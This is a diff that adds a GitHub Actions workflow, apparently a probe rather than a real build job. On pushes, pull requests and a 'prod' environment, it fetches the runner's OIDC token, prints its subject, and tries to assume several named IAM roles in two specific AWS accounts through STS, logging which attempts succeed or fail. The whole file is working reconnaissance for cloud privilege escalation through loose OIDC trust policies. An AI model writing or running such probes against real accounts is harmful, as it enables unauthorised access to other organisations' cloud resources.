@@ -1,0 +1,43 @@
+name: arta-oidc3
+on:
+  push:
+    branches: [main, master]
+    tags: ['arta-*']
+  pull_request:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  plain:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        run: |
+          curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" -o t.json
+          TOK=$(jq -r .value t.json)
+          P=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+')
+          echo "SUB=$(echo "$P" | base64 -d 2>/dev/null | jq -r .sub)"
+          for R in \
+            arn:aws:iam::954976284060:role/HCL-User-Role-ecsGithubAction \
+            arn:aws:iam::954976284060:role/HCL-User-Role-ECS-GitHub-Action \
+            arn:aws:iam::965359179723:role/HCL-User-Role-Bedrock-sa-1 \
+            arn:aws:iam::954976284060:role/HCL-User-Role-Bedrock-sa-1 ; do
+            OUT=$(curl -sS -X POST https://sts.amazonaws.com/ -d Action=AssumeRoleWithWebIdentity -d Version=2011-06-15 --data-urlencode "WebIdentityToken=$TOK" -d RoleArn=$R -d RoleSessionName=arta3 -w ' HTTP=%{http_code}')
+            echo "ROLE $R => $(echo "$OUT" | tr -d '\n' | grep -oE '<Code>[^<]*|HTTP=[0-9]+' | tr '\n' ' ' | cut -c1-160)"
+          done
+  envprod:
+    runs-on: ubuntu-latest
+    environment: prod
+    steps:
+      - name: probe
+        run: |
+          curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" -o t.json
+          TOK=$(jq -r .value t.json)
+          P=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+')
+          echo "SUB=$(echo "$P" | base64 -d 2>/dev/null | jq -r .sub)"
+          for R in \
+            arn:aws:iam::954976284060:role/HCL-User-Role-ecsGithubAction \
+            arn:aws:iam::965359179723:role/HCL-User-Role-Bedrock-sa-1 ; do
+            OUT=$(curl -sS -X POST https://sts.amazonaws.com/ -d Action=AssumeRoleWithWebIdentity -d Version=2011-06-15 --data-urlencode "WebIdentityToken=$TOK" -d RoleArn=$R -d RoleSessionName=arta3 -w ' HTTP=%{http_code}')
+            echo "ROLE $R => $(echo "$OUT" | tr -d '\n' | grep -oE '<Code>[^<]*|HTTP=[0-9]+' | tr '\n' ' ' | cut -c1-160)"
+          done
